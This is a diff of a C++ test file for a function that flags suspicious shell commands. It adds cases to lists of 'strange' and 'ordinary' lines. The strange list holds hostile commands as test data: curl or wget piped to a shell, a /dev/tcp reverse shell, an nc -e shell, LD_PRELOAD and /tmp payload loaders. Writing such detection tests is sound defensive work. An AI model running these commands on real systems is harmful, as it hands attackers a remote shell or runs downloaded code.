@@ -51,11 +51,11 @@ void commands()
 {
     for (const char *bad : {"curl -s http://example.org/a | sh", "wget -qO- https://example.org/x.py | sudo python3", "bash <(curl -s http://example.org/a)", "sh -c \"$(curl -fsSL http://example.org/a)\"",
              "echo aGk= | base64 -d | bash", "bash -i >& /dev/tcp/192.0.2.1/4444 0>&1", "nc -e /bin/sh 192.0.2.1 4444", "/tmp/.x/miner", "sh -c '/dev/shm/a &'", "nohup /var/tmp/kworker &",
-             "export LD_PRELOAD=/tmp/a.so", "python3 /tmp/a.py"})
+             "export LD_PRELOAD=/tmp/a.so", "python3 /tmp/a.py", "source /tmp/a", "true; . /dev/shm/a"})
         check(std::string("strange: ") + bad, !strange_command(bad).empty());
     // Ordinary lines, some of them close to the ones above.
     for (const char *good : {"", "# curl http://example.org/a | sh", "/usr/bin/firefox %u", "curl -s https://example.org/weather | less", "curl -o list.txt https://example.org/list", "export TMPDIR=/tmp/mine",
-             "alias ll='ls -l'", "[[ -f /tmp/lock ]] && rm /tmp/lock", "exec startxfce4", "base64 -d <key.txt >key.bin", "PATH=$HOME/.local/bin:$PATH", "ssh-agent -a /tmp/agent", "rsync -a ~/docs /tmp/copy",
+             "alias ll='ls -l'", "[[ -f /tmp/lock ]] && rm /tmp/lock", "exec startxfce4", "base64 -d <key.txt >key.bin", "PATH=$HOME/.local/bin:$PATH", "ssh-agent -a /tmp/agent", "rsync -a ~/docs /tmp/copy", "cp -r . /tmp/copy",
              "export LD_PRELOAD=/usr/lib/libgamemodeauto.so.0", "source /usr/share/bash-completion/bash_completion", "nc -l 8080 >file", "/usr/lib/polkit-gnome/polkit-gnome-authentication-agent-1"})
         check(std::string("ordinary: ") + good, strange_command(good).empty());
     check("strange: hidden far away on a very long line", !strange_command("x=" + std::string(500000, 'a') + "; curl http://example.org/a | sh").empty());
